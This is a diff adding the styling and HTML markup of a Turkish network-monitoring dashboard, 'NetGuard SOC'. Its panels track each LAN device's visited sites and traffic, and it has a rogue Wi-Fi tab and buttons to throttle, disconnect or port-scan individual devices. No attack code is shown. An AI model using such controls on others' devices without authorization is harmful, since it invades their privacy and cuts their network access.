+.tag-custom-type{font-size:9.5px;color:var(--violet);font-weight:600}
+
+.toggle-lbl{
+  display:inline-flex;align-items:center;gap:7px;font-size:12px;color:var(--muted);
+  background:#080c17;border:1px solid var(--border);padding:7.5px 12px;
+  border-radius:var(--radius-sm);cursor:pointer;user-select:none;transition:border-color .15s;
+}
+.toggle-lbl:hover{border-color:var(--border-hi);color:var(--text)}
+.toggle-lbl input{accent-color:var(--cyan);cursor:pointer}
+
+/* --- TABLE --- */
+.table-wrap{overflow-x:auto;border-radius:10px;border:1px solid var(--border)}
+table{width:100%;border-collapse:collapse;min-width:1180px}
+thead th{
+  text-align:left;font-size:10.5px;color:var(--muted);font-weight:600;letter-spacing:0.06em;
+  padding:11px 12px;border-bottom:1px solid var(--border);text-transform:uppercase;
+  background:#090e1a;position:sticky;top:0;z-index:2;
+}
+td{padding:11px 12px;font-size:12.5px;border-bottom:1px solid rgba(148,163,184,0.07);vertical-align:middle;font-variant-numeric:tabular-nums}
+tbody tr{transition:background .12s ease}
+tbody tr:nth-child(even){background:rgba(255,255,255,0.01)}
+tbody tr:hover{background:rgba(56,189,248,0.055)}
+tbody tr.row-blocked{background:rgba(251,113,133,0.06)}
+tbody tr.row-watch{background:rgba(129,140,248,0.07)}
+
+.mono{font-family:'JetBrains Mono',Consolas,monospace;font-size:11.8px;font-variant-numeric:tabular-nums}
+.tag{display:inline-flex;align-items:center;gap:5px;padding:3.5px 9px;border-radius:99px;font-size:11px;font-weight:600}
+.tag::before{content:"";width:6px;height:6px;border-radius:50%;background:currentColor;flex:none}
+.tag-on{background:rgba(52,211,153,0.11);color:var(--green);border:1px solid rgba(52,211,153,0.26)}
+.tag-off{background:rgba(100,116,139,0.14);color:var(--muted);border:1px solid rgba(100,116,139,0.18)}
+.tag-off::before{box-shadow:none}
+.tag-blk{background:rgba(251,113,133,0.13);color:var(--red);border:1px solid rgba(251,113,133,0.3)}
+.tag-watch{background:rgba(129,140,248,0.15);color:var(--indigo);border:1px solid rgba(129,140,248,0.34)}
+.tag-rogue{background:rgba(251,191,36,0.14);color:var(--amber);border:1px solid rgba(251,191,36,0.32)}
+.tag-on::before,.tag-blk::before,.tag-watch::before,.tag-rogue::before{box-shadow:0 0 6px currentColor}
+
+.port-badge{
+  display:inline-block;background:rgba(56,189,248,0.09);color:var(--cyan);
+  padding:2px 7px;border-radius:5px;font-size:10.5px;margin:1px 2px;
+  font-family:'JetBrains Mono',Consolas,monospace;border:1px solid rgba(56,189,248,0.2);
+}
+.edit-icon{
+  display:inline-flex;align-items:center;justify-content:center;
+  width:20px;height:20px;border-radius:5px;cursor:pointer;color:var(--dim);
+  margin-left:4px;vertical-align:middle;transition:all .14s ease;
+}
+.edit-icon:hover{color:var(--cyan);background:rgba(56,189,248,0.12)}
+
+/* --- BUTTON SYSTEM --- */
+.btn-group{display:flex;gap:6px;flex-wrap:wrap;align-items:center}
+.btn{
+  padding:7px 12px;border-radius:8px;font-size:11.8px;font-weight:600;cursor:pointer;
+  border:1px solid transparent;transition:all .15s ease;white-space:nowrap;
+  text-decoration:none;display:inline-flex;align-items:center;gap:6px;
+  box-shadow:inset 0 1px 0 rgba(255,255,255,0.05);
+}
+.btn:active:not(:disabled){transform:scale(0.97)}
+.btn-watch{background:rgba(129,140,248,0.14);color:var(--indigo);border-color:rgba(129,140,248,0.32)}
+.btn-watch:hover:not(:disabled){background:rgba(129,140,248,0.24);border-color:rgba(129,140,248,0.55)}
+.btn-watch.active{background:var(--indigo);color:#06080f;border-color:var(--indigo)}
+.btn-block{background:rgba(251,113,133,0.14);color:var(--red);border-color:rgba(251,113,133,0.32)}
+.btn-block:hover:not(:disabled){background:rgba(251,113,133,0.24);border-color:rgba(251,113,133,0.55)}
+.btn-block.active{background:var(--red);color:#06080f;border-color:var(--red)}
+.btn-amber{background:rgba(251,191,36,0.14);color:var(--amber);border-color:rgba(251,191,36,0.32)}
+.btn-amber:hover:not(:disabled){background:rgba(251,191,36,0.24);border-color:rgba(251,191,36,0.55)}
+.btn-amber.active{background:var(--amber);color:#06080f;border-color:var(--amber)}
+.btn-norm{background:rgba(52,211,153,0.14);color:var(--green);border-color:rgba(52,211,153,0.32)}
+.btn-norm:hover:not(:disabled){background:rgba(52,211,153,0.24);border-color:rgba(52,211,153,0.55)}
+.btn-ghost{background:#101729;color:var(--text);border-color:var(--border-hi)}
+.btn-ghost:hover:not(:disabled){border-color:rgba(56,189,248,0.55);color:var(--cyan);background:#142038}
+.btn:disabled{opacity:0.35;cursor:not-allowed}
+.btn:focus-visible, .filter-btn:focus-visible, .nav-item:focus-visible,
+.search-input:focus-visible, select.dev-select:focus-visible{
+  outline:2px solid var(--cyan);outline-offset:2px;
+}
+
+/* --- FEEDS & CARDS --- */
+.feed{max-height:480px;overflow-y:auto;display:flex;flex-direction:column;gap:7px}
+.site-card{
+  display:flex;align-items:center;justify-content:space-between;gap:12px;
+  padding:10px 13px;background:#080c17;border:1px solid var(--border);
+  border-radius:10px;font-size:12.5px;transition:border-color .14s;
+}
+.site-card:hover{border-color:var(--border-hi)}
+.site-left{display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.site-brand{font-weight:600;font-size:13px;color:var(--text)}
+.site-root{font-family:'JetBrains Mono',Consolas,monospace;font-size:11.5px;color:var(--green);background:rgba(52,211,153,0.1);border:1px solid rgba(52,211,153,0.2);padding:2px 8px;border-radius:6px}
+.site-dev{font-size:11.5px;color:var(--cyan);background:rgba(56,189,248,0.1);padding:2.5px 9px;border-radius:99px;font-weight:500;display:inline-flex;align-items:center;gap:5px}
+.site-raw{font-size:11px;color:var(--dim);font-family:'JetBrains Mono',Consolas,monospace}
+
+.feed-item{display:flex;align-items:center;gap:12px;padding:9px 12px;background:#080c17;border:1px solid var(--border);border-radius:9px;font-size:12px;transition:border-color .14s,background .14s}
+.feed-item:hover{border-color:var(--border-hi);background:#0b1121}
+.feed-time{color:var(--dim);font-family:'JetBrains Mono',Consolas,monospace;font-size:11px;white-space:nowrap}
+.feed-ip{color:var(--cyan);font-family:'JetBrains Mono',Consolas,monospace;min-width:112px;font-weight:600}
+.feed-proto{font-size:10px;padding:2px 7px;border-radius:5px;background:rgba(251,191,36,0.14);color:var(--amber);font-weight:700;white-space:nowrap}
+.feed-proto.blk{background:rgba(251,113,133,0.18);color:var(--red)}
+
+.step-item{display:flex;gap:12px;padding:10px 12px;background:#080c17;border-left:3px solid var(--cyan);border-radius:0 9px 9px 0;font-size:12px;align-items:flex-start}
+.step-item.APP{border-left-color:var(--green)}
+.step-item.BLOCK{border-left-color:var(--red)}
+.step-item.MODE{border-left-color:var(--amber)}
+.step-item.CONN{border-left-color:var(--indigo)}
+
+.focus-banner{
+  background:linear-gradient(135deg,rgba(129,140,248,0.14),rgba(56,189,248,0.06));
+  border:1px solid rgba(129,140,248,0.28);border-radius:var(--radius);
+  padding:18px 22px;margin-bottom:20px;display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:16px;
+}
+.ap-banner{
+  background:linear-gradient(135deg,rgba(251,191,36,0.12),rgba(56,189,248,0.06));
+  border:1px solid rgba(251,191,36,0.3);border-radius:var(--radius);padding:20px;margin-bottom:20px;
+}
+
+.section{display:none}
+.section.active{display:block;animation:fadeIn .18s ease}
+@keyframes fadeIn{from{opacity:0;transform:translateY(4px)}to{opacity:1;transform:translateY(0)}}
+
+.empty-state{text-align:center;padding:36px 20px;color:var(--muted);font-size:13px}
+.empty-state .es-icon{
+  width:44px;height:44px;border-radius:12px;background:rgba(56,189,248,0.08);
+  border:1px solid rgba(56,189,248,0.18);color:var(--cyan);
+  display:grid;place-items:center;margin:0 auto 12px;
+}
+
+/* --- TOAST NOTIFICATIONS --- */
+.toast-stack{position:fixed;bottom:20px;right:20px;z-index:999;display:flex;flex-direction:column;gap:8px;pointer-events:none}
+.toast{
+  pointer-events:auto;min-width:250px;max-width:380px;padding:11px 14px;border-radius:10px;
+  background:rgba(13,19,33,0.96);border:1px solid var(--border-hi);color:var(--text);
+  font-size:12.5px;box-shadow:0 12px 30px rgba(0,0,0,0.6);backdrop-filter:blur(10px);
+  display:flex;align-items:center;gap:9px;animation:toastIn .2s ease;
+}
+.toast.ok{border-color:rgba(52,211,153,0.45)}
+.toast.err{border-color:rgba(251,113,133,0.45)}
+.toast.info{border-color:rgba(56,189,248,0.45)}
+@keyframes toastIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
+
+@media(max-width:1050px){.grid-focus{grid-template-columns:1fr}}
+@media(max-width:1150px){.grid-2{grid-template-columns:repeat(auto-fit,minmax(340px,1fr))}}
+@media(max-width:900px){
+  .sidebar{width:68px;padding:16px 8px}
+  .brand-info,.nav-section-lbl,.nav-label,.nav-badge,.sys-box{display:none}
+  .nav-item{justify-content:center;padding:11px}
+  .main{margin-left:68px;max-width:calc(100vw - 68px);padding:18px}
+}
+
+/* --- GELİŞMİŞ CANLI AĞ HARİTASI v2 (500+ CİHAZ ÖLÇEKLENEBİLİR SOC) --- */
+.topo-controls{display:flex;gap:8px;flex-wrap:wrap;align-items:center;margin-bottom:12px}
+.topo-controls .search-input{min-width:210px;max-width:300px;padding:7.5px 12px 7.5px 34px;font-size:12px}
+.topo-breadcrumb{display:flex;align-items:center;gap:6px;flex-wrap:wrap;margin-bottom:10px;font-size:12px;color:var(--muted)}
+.topo-crumb{background:#0a101f;border:1px solid var(--border);color:var(--text);padding:4.5px 10px;border-radius:8px;cursor:pointer;font-weight:600;font-size:11.5px;transition:all .15s;display:inline-flex;align-items:center;gap:5px}
+.topo-crumb:hover{border-color:rgba(56,189,248,0.5);color:var(--cyan)}
+.topo-crumb.active{background:rgba(56,189,248,0.12);border-color:rgba(56,189,248,0.4);color:var(--cyan);cursor:default}
+.topo-pager{margin-left:auto;display:flex;align-items:center;gap:6px;font-size:11.5px;color:var(--muted)}
+.topo-pager button{background:#0a101f;border:1px solid var(--border);color:var(--text);padding:4px 9px;border-radius:7px;cursor:pointer;font-size:11.5px;font-weight:600}
+.topo-pager button:hover:not(:disabled){border-color:var(--cyan);color:var(--cyan)}
+.topo-pager button:disabled{opacity:0.35;cursor:not-allowed}
+.topo-shell{display:grid;grid-template-columns:1fr 330px;gap:14px;align-items:stretch}
+.topo-stage{position:relative;background:radial-gradient(circle at 50% 50%, #0d1629 0%, #050810 100%);border:1px solid var(--border);border-radius:12px;overflow:hidden;min-height:590px}
+.topo-stage canvas{width:100%;height:590px;display:block;cursor:grab}
+.topo-stage canvas.grabbing{cursor:grabbing}
+.topo-zoom-bar{position:absolute;bottom:14px;right:14px;display:flex;gap:5px;background:rgba(9,13,22,0.92);border:1px solid var(--border);padding:5px;border-radius:10px;backdrop-filter:blur(8px);z-index:4}
+.topo-zoom-bar button{background:#101729;border:1px solid var(--border-hi);color:var(--text);width:30px;height:28px;border-radius:7px;cursor:pointer;font-weight:700;font-size:13px;transition:border-color .15s,color .15s}
+.topo-zoom-bar button:hover{border-color:var(--cyan);color:var(--cyan)}
+.topo-legend{position:absolute;top:12px;left:12px;display:flex;gap:10px;flex-wrap:wrap;background:rgba(9,13,22,0.86);border:1px solid var(--border);padding:6px 11px;border-radius:9px;font-size:11px;color:var(--muted);pointer-events:none;backdrop-filter:blur(6px);z-index:4}
+.topo-tooltip{position:absolute;pointer-events:none;background:rgba(9,13,22,0.97);border:1px solid var(--border-hi);border-radius:9px;padding:8px 11px;font-size:11.5px;color:var(--text);box-shadow:0 8px 24px rgba(0,0,0,0.68);display:none;z-index:6;max-width:255px}
+.topo-inspector{background:#090d16;border:1px solid var(--border);border-radius:12px;padding:16px;display:flex;flex-direction:column;gap:12px;max-height:590px;overflow-y:auto}
+.topo-kv{display:flex;justify-content:space-between;gap:8px;font-size:12px;padding:6px 0;border-bottom:1px solid rgba(255,255,255,0.04)}
+.topo-kv span:first-child{color:var(--muted);flex-shrink:0}
+.topo-kv span:last-child{text-align:right;word-break:break-word}
+.topo-actions-grid{display:grid;grid-template-columns:1fr 1fr;gap:7px;margin-top:4px}
+.topo-actions-grid .btn{justify-content:center;width:100%}
+
+/* --- 500+ CİHAZ YOĞUNLUK MATRİSİ (HEATMAP GRID) --- */
+.topo-matrix{display:none;height:590px;overflow-y:auto;padding:52px 16px 16px;flex-direction:column;gap:14px}
+.topo-matrix.active{display:flex}
+.tm-group{background:rgba(13,19,33,0.75);border:1px solid var(--border);border-radius:11px;padding:12px}
+.tm-group-head{display:flex;justify-content:space-between;align-items:center;margin-bottom:10px;cursor:pointer;user-select:none}
+.tm-group-title{font-size:12.5px;font-weight:700;color:var(--text);display:flex;align-items:center;gap:8px}
+.tm-group-meta{font-size:11px;color:var(--muted);font-family:'JetBrains Mono',Consolas,monospace}
+.tm-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(58px,1fr));gap:6px}
+.tm-tile{position:relative;background:#0c1424;border:1px solid #24324d;border-radius:7px;padding:6px 4px;text-align:center;cursor:pointer;transition:transform .12s,border-color .12s,box-shadow .12s;user-select:none}
+.tm-tile:hover{transform:translateY(-2px);border-color:var(--cyan);box-shadow:0 4px 12px rgba(56,189,248,0.2);z-index:2}
+.tm-tile.selected{border-color:var(--cyan);box-shadow:0 0 0 2px rgba(56,189,248,0.45)}
+.tm-tile.st-active{background:#0d2320;border-color:rgba(52,211,153,0.45)}
+.tm-tile.st-own{background:#0b2a42;border-color:var(--cyan)}
+.tm-tile.st-watch{background:#1f224b;border-color:var(--indigo)}
+.tm-tile.st-throttle{background:#30250d;border-color:var(--amber)}
+.tm-tile.st-block{background:#38141f;border-color:var(--red)}
+.tm-tile.st-passive{background:#0b111e;border-color:#1e293b;opacity:0.55}
+.tm-tile.dimmed{opacity:0.15}
+.tm-oct{font-family:'JetBrains Mono',Consolas,monospace;font-size:11px;font-weight:700;color:var(--text);line-height:1.1}
+.tm-sub{font-size:9px;color:var(--muted);white-space:nowrap;overflow:hidden;text-overflow:ellipsis;margin-top:2px}
+.sim-banner{background:rgba(251,191,36,0.10);border:1px solid rgba(251,191,36,0.32);color:var(--amber);font-size:11.5px;padding:7px 12px;border-radius:9px;margin-bottom:10px;display:none;align-items:center;justify-content:space-between;gap:10px}
+@media(max-width:1100px){.topo-shell{grid-template-columns:1fr}.topo-inspector{max-height:none}}
+
+/* --- CANLI AĞ HARİTASI TAM ODAK MODU --- */
+body.topo-focus-mode .kpi-grid{display:none}
+body.topo-focus-mode .main{padding:16px 24px 18px}
+body.topo-focus-mode .topbar{margin:-16px -24px 14px;padding:12px 24px}
+body.topo-focus-mode #tab-topology .panel{padding:14px 16px;margin-bottom:0}
+body.topo-focus-mode #tab-topology .panel-head{margin-bottom:10px}
+body.topo-focus-mode .topo-controls{margin-bottom:8px}
+body.topo-focus-mode .topo-breadcrumb{margin-bottom:8px}
+body.topo-focus-mode .topo-stage{min-height:calc(100vh - 235px);height:calc(100vh - 235px)}
+body.topo-focus-mode .topo-stage canvas{height:100%}
+body.topo-focus-mode .topo-matrix{height:calc(100vh - 235px)}
+body.topo-focus-mode .topo-inspector{max-height:calc(100vh - 235px);height:calc(100vh - 235px)}
+@media(max-width:1100px){
+  body.topo-focus-mode .topo-stage{min-height:520px;height:520px}
+  body.topo-focus-mode .topo-inspector{height:auto;max-height:none}
+}
+</style>
+</head>
+<body>
+
+<aside class="sidebar">
+  <div class="brand">
+    <div class="brand-icon">NG</div>
+    <div class="brand-info">
+      <div class="brand-head">
+        <span class="brand-title">NetGuard SOC</span>
+        <span class="brand-ver">v5.0</span>
+      </div>
+      <div class="brand-sub">Rogue AP & DPI Merkezi</div>
+    </div>
+  </div>
+
+  <div class="nav-section-lbl">Menü</div>
+  <nav class="nav">
+    <div class="nav-item active" data-tab="overview" tabindex="0" title="Genel Bakış">
+      <span class="nav-text"><svg class="ico" viewBox="0 0 24 24"><rect x="3" y="3" width="7" height="9" rx="1.5"/><rect x="14" y="3" width="7" height="5" rx="1.5"/><rect x="14" y="12" width="7" height="9" rx="1.5"/><rect x="3" y="16" width="7" height="5" rx="1.5"/></svg><span class="nav-label">Genel Bakış</span></span>
+    </div>
+    <div class="nav-item" data-tab="devices" tabindex="0" title="Cihazlar & Kontrol">
+      <span class="nav-text"><svg class="ico" viewBox="0 0 24 24"><rect x="2" y="3" width="20" height="14" rx="2"/><line x1="8" y1="21" x2="16" y2="21"/><line x1="12" y1="17" x2="12" y2="21"/></svg><span class="nav-label">Cihazlar & Kontrol</span></span>
+      <span class="nav-badge" id="navDevCount">0</span>
+    </div>
+    <div class="nav-item" data-tab="focus" tabindex="0" title="Cihaz Odak & Analiz">
+      <span class="nav-text"><svg class="ico" viewBox="0 0 24 24"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/><line x1="12" y1="2" x2="12" y2="4"/><line x1="12" y1="20" x2="12" y2="22"/><line x1="2" y1="12" x2="4" y2="12"/><line x1="20" y1="12" x2="22" y2="12"/></svg><span class="nav-label">Cihaz Odak</span></span>
+      <span class="nav-badge" id="navFocusBadge">ODAK</span>
+    </div>
+    <div class="nav-item" data-tab="rogue" tabindex="0" title="Sahte Wi-Fi (Rogue AP)">
+      <span class="nav-text"><svg class="ico" viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><circle cx="12" cy="20" r="1"/></svg><span class="nav-label">Sahte Wi-Fi</span></span>
+      <span class="nav-badge" id="navWifiBadge">KAPALI</span>
+    </div>
+    <div class="nav-item" data-tab="dns" tabindex="0" title="Ziyaret Edilen Siteler">
+      <span class="nav-text"><svg class="ico" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/></svg><span class="nav-label">Ziyaret Edilen Siteler</span></span>
+      <span class="nav-badge" id="navDnsCount">0</span>
+    </div>
+    <div class="nav-item" data-tab="topology" tabindex="0" title="Canlı Ağ Haritası">
+      <span class="nav-text"><svg class="ico" viewBox="0 0 24 24"><circle cx="12" cy="12" r="2.5"/><circle cx="5" cy="6" r="2"/><circle cx="19" cy="6" r="2"/><circle cx="5" cy="18" r="2"/><circle cx="19" cy="18" r="2"/><line x1="6.7" y1="7.2" x2="10.1" y2="10.3"/><line x1="17.3" y1="7.2" x2="13.9" y2="10.3"/><line x1="6.7" y1="16.8" x2="10.1" y2="13.7"/><line x1="17.3" y1="16.8" x2="13.9" y2="13.7"/></svg><span class="nav-label">Canlı Ağ Haritası</span></span>
+    </div>
+    <div class="nav-item" data-tab="events" tabindex="0" title="Olay Günlüğü">
+      <span class="nav-text"><svg class="ico" viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg><span class="nav-label">Olay Günlüğü</span></span>
+      <span class="nav-badge" id="navEvCount">0</span>
+    </div>
+  </nav>
+
+  <div class="sys-box">
+    <div class="sys-head"><span>Sistem Durumu</span><span class="c-cyan">LAN</span></div>
+    <div class="sys-row"><span>Arayüz</span><span class="sys-val" id="sbIface">-</span></div>
+    <div class="sys-row"><span>Alt Ağ</span><span class="sys-val" id="sbNet">-</span></div>
+    <div class="sys-row"><span>Modem</span><span class="sys-val" id="sbGw">-</span></div>
+    <div class="sys-row"><span>Bu PC</span><span class="sys-val" id="sbOwn">-</span></div>
+    <div class="sys-row"><span>DPI Motoru</span><span class="sys-val" id="sbScapy">-</span></div>
+  </div>
+</aside>
+
+<main class="main">
+  <div class="topbar">
+    <div>
+      <h1 class="page-title" id="pageTitle">Ağ İzleme, Sahte Wi-Fi ve Cihaz Analiz Merkezi</h1>
+      <div class="page-sub" id="metaLine">Sistem verileri yükleniyor...</div>
+    </div>
+    <div class="top-actions">
+      <button class="btn btn-ghost" onclick="triggerScan()"><svg class="ico ico-sm" viewBox="0 0 24 24"><polyline points="23 4 23 10 17 10"/><path d="M20.49 15a9 9 0 1 1-2.12-9.36L23 10"/></svg> Şimdi Tara</button>
+      <a class="btn btn-ghost" href="/api/export_dns.csv"><svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg> Site Raporu (CSV)</a>
+      <a class="btn btn-ghost" href="/api/export_vulns.csv"><svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg> Zafiyet Raporu (CSV)</a>
+      <div class="status-pill">
+        <div class="dot" id="statusDot"></div>
+        <span id="statusText">BAĞLANIYOR</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- KPI ROW -->
+  <div class="kpi-grid">
+    <div class="kpi">
+      <div class="kpi-lbl"><span>İndirme Hızı</span><span class="c-green">↓ RX</span></div>
+      <div class="kpi-val c-green" id="kpiDown">0.00 Mbps</div>
+      <div class="kpi-sub" id="kpiDownSub">Zirve: 0.00 Mbps</div>
+    </div>
+    <div class="kpi">
+      <div class="kpi-lbl"><span>Yükleme Hızı</span><span class="c-cyan">↑ TX</span></div>
+      <div class="kpi-val c-cyan" id="kpiUp">0.00 Mbps</div>
+      <div class="kpi-sub" id="kpiUpSub">Zirve: 0.00 Mbps</div>
+    </div>
+    <div class="kpi">
+      <div class="kpi-lbl"><span>Modem Gecikmesi</span><span>GW</span></div>
+      <div class="kpi-val" id="kpiGw">-- ms</div>
+      <div class="kpi-sub" id="kpiGwSub">Ölçülüyor...</div>
+    </div>
+    <div class="kpi">
+      <div class="kpi-lbl"><span>İnternet Gecikmesi</span><span>WAN</span></div>
+      <div class="kpi-val" id="kpiInet">-- ms</div>
+      <div class="kpi-sub" id="kpiInetSub">Ölçülüyor...</div>
+    </div>
+    <div class="kpi">
+      <div class="kpi-lbl"><span>Aktif Cihazlar</span><span class="c-violet">LAN</span></div>
+      <div class="kpi-val c-violet" id="kpiDevs">0</div>
+      <div class="kpi-sub" id="kpiDevsSub">Toplam kayıt: 0</div>
+    </div>
+    <div class="kpi">
+      <div class="kpi-lbl"><span>Oturum Veri Toplamı</span><span>IO</span></div>
+      <div class="kpi-val" id="kpiTot">0 B</div>
+      <div class="kpi-sub" id="kpiTotSub">↑ 0 B · Bağlantı: 0</div>
+    </div>
+  </div>
+
+  <!-- TAB 1: GENEL BAKIŞ -->
+  <section class="section active" id="tab-overview">
+    <div class="grid-2">
+      <div class="panel">
+        <div class="panel-head">
+          <div>
+            <h2 class="panel-title">Canlı Bant Genişliği (Mbps)</h2>
+            <div class="panel-hint"><span class="c-green">● İndirme</span> &nbsp; <span class="c-cyan">● Yükleme</span> (Son 5 Dakika)</div>
+          </div>
+        </div>
+        <canvas id="trafficChart"></canvas>
+      </div>
+      <div class="panel">
+        <div class="panel-head">
+          <div>
+            <h2 class="panel-title">Ağ Gecikmesi / Ping (ms)</h2>
+            <div class="panel-hint"><span class="c-cyan">● Modem</span> &nbsp; <span class="c-amber">● İnternet</span></div>
+          </div>
+        </div>
+        <canvas id="pingChart"></canvas>
+      </div>
+    </div>
+
+    <div class="panel">
+      <div class="panel-head">
+        <div>
+          <h2 class="panel-title"><svg class="ico" viewBox="0 0 24 24"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg> Ağ Yoğunluğu & Trafik Doluluğu</h2>
+          <div class="panel-hint">Bant genişliği kullanım oranı, toplam ping isteği ve açık bağlantı yoğunluğu</div>
+        </div>
+      </div>
+      <div class="density-grid">
+        <div class="density-item">
+          <div class="density-lbl">↓ İndirme Doluluğu <span class="mono c-green" id="densDownPct">0%</span></div>
+          <div class="bar-track"><div class="bar-fill" id="densDownBar" style="width:0%"></div></div>
+          <div class="density-sub" id="densDownSub">0.00 / 0.00 Mbps (zirveye göre)</div>
+        </div>
+        <div class="density-item">
+          <div class="density-lbl">↑ Yükleme Doluluğu <span class="mono c-cyan" id="densUpPct">0%</span></div>
+          <div class="bar-track"><div class="bar-fill" id="densUpBar" style="width:0%;background:linear-gradient(90deg,var(--cyan),var(--indigo))"></div></div>
+          <div class="density-sub" id="densUpSub">0.00 / 0.00 Mbps (zirveye göre)</div>
+        </div>
+        <div class="density-item">
+          <div class="density-lbl">📡 Toplam Ping İsteği</div>
+          <div class="density-big mono" id="densPingCount">0</div>
+          <div class="density-sub" id="densPingSub">Modem + İnternet · başarı oranı -</div>
+        </div>
+        <div class="density-item">
+          <div class="density-lbl">🔗 Açık Bağlantı / İstek</div>
+          <div class="density-big mono" id="densConnCount">0</div>
+          <div class="density-sub">Anlık aktif soket sayısı</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="grid-2">
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title"><svg class="ico" viewBox="0 0 24 24"><path d="M8.5 14.5A2.5 2.5 0 0 0 11 12c0-1.38-.5-2-1-3-1.072-2.143-.224-4.054 2-6 .5 2.5 2 4.9 4 6.5 2 1.6 3 3.5 3 5.5a7 7 0 1 1-14 0c0-1.153.433-2.294 1-3a2.5 2.5 0 0 0 2.5 2.5z"/></svg> En Çok Veri Harcayan Cihazlar</h2>
+          <span class="panel-hint">Anlık & Toplam Trafik</span>
+        </div>
+        <div class="bar-list" id="topTalkersBox"></div>
+      </div>
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title"><svg class="ico" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/></svg> En Çok Ziyaret Edilen Platformlar</h2>
+          <span class="panel-hint">Sadeleştirilmiş Site Analizi</span>
+        </div>
+        <div class="bar-list" id="topAppsBox"></div>
+      </div>
+    </div>
+
+    <div class="grid-2">
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title">Son Ziyaret Edilen Siteler (Temiz Görünüm)</h2>
+          <span class="panel-hint">Arka plan telemetrileri filtrelendi</span>
+        </div>
+        <div class="feed" id="miniDnsFeed" style="max-height:280px"></div>
+      </div>
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title">Son Ağ ve Güvenlik Olayları</h2>
+          <span class="panel-hint">logs/events.log</span>
+        </div>
+        <div class="feed" id="miniEventFeed" style="max-height:280px"></div>
+      </div>
+    </div>
+  </section>
+
+  <!-- TAB 2: CİHAZLAR & KONTROL -->
+  <section class="section" id="tab-devices">
+    <div class="panel">
+      <div class="panel-head">
+        <div>
+          <h2 class="panel-title">Ağdaki Cihazlar, Özel Etiketler ve Erişim Kontrolü</h2>
+          <div class="panel-hint"><b>👁️ İzle</b>: Trafik ve siteleri izle · <b>🐌 Yavaşlat</b>: Hızı sınırla · <b>⛔ Ağdan At</b>: Bağlantıyı kes · <b>🔍 Tara</b>: Açık portları tara</div>
+        </div>
+        <a class="btn btn-norm" href="/api/export_devices.csv"><svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg> Cihaz Listesini İndir (CSV)</a>
+      </div>
+
+      <div class="toolbar">
+        <input class="search-input" id="devSearch" placeholder="IP, MAC, özel isim, üretici, cihaz türü veya son site ara...">
+        <button class="filter-btn active" data-filter="all">Tümü</button>
+        <button class="filter-btn" data-filter="active">Sadece Aktifler</button>
+        <button class="filter-btn" data-filter="controlled">İzlenen / Kısıtlananlar</button>
+        <span class="dev-count-hint" id="devCountHint"></span>
+      </div>
+
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr>
+              <th>IP Adresi</th>
+              <th>Cihaz Adı / Türü</th>
+              <th>MAC / Üretici</th>
+              <th>Son Ziyaret & Portlar</th>
+              <th>Anlık Hız (↓/↑)</th>
+              <th>Toplam Veri</th>
+              <th>Ping</th>
+              <th>Durum</th>
+              <th>Müdahale & Odak</th>
+            </tr>
+          </thead>
+          <tbody id="devTableBody"></tbody>
+        </table>
+      </div>
+    </div>
+  </section>
+
+  <!-- TAB 3: CİHAZ ODAK & DERİN ANALİZ PANELİ -->
+  <section class="section" id="tab-focus">
+    <div class="toolbar">
+      <select class="dev-select" id="focusSelect"></select>
+      <button class="btn btn-ghost" onclick="switchTab('devices')">← Cihaz Listesine Dön</button>
+    </div>
+
+    <div id="focusEmpty" class="panel" style="text-align:center;padding:42px;color:var(--muted)">
+      Henüz odaklanılacak bir cihaz seçilmedi. Yukarıdaki listeden bir cihaz seçin veya Cihazlar sekmesinden <b>"👁️ İzle"</b> butonuna basın.
+    </div>
+
+    <div id="focusContent" style="display:none">
+      <div class="focus-banner">
+        <div>
+          <div class="brand-sub" id="fcSub">HEDEF CİHAZ ODAK MODU</div>
+          <h2 style="margin:4px 0;font-size:22px" id="fcTitle">192.168.1.x</h2>
+          <div style="font-size:12px;color:var(--muted)" id="fcMeta">MAC: - · Üretici: -</div>
+        </div>
+        <div class="btn-group" id="fcActions"></div>
+      </div>
+
+      <div class="kpi-grid">
+        <div class="kpi">
+          <div class="kpi-lbl"><span>Cihaz İndirme Hızı</span><span class="c-green">↓ RX</span></div>
+          <div class="kpi-val c-green" id="fcDown">0.0 Kbps</div>
+          <div class="kpi-sub" id="fcDownPeak">Zirve: 0.0 Kbps</div>
+        </div>
+        <div class="kpi">
+          <div class="kpi-lbl"><span>Cihaz Yükleme Hızı</span><span class="c-cyan">↑ TX</span></div>
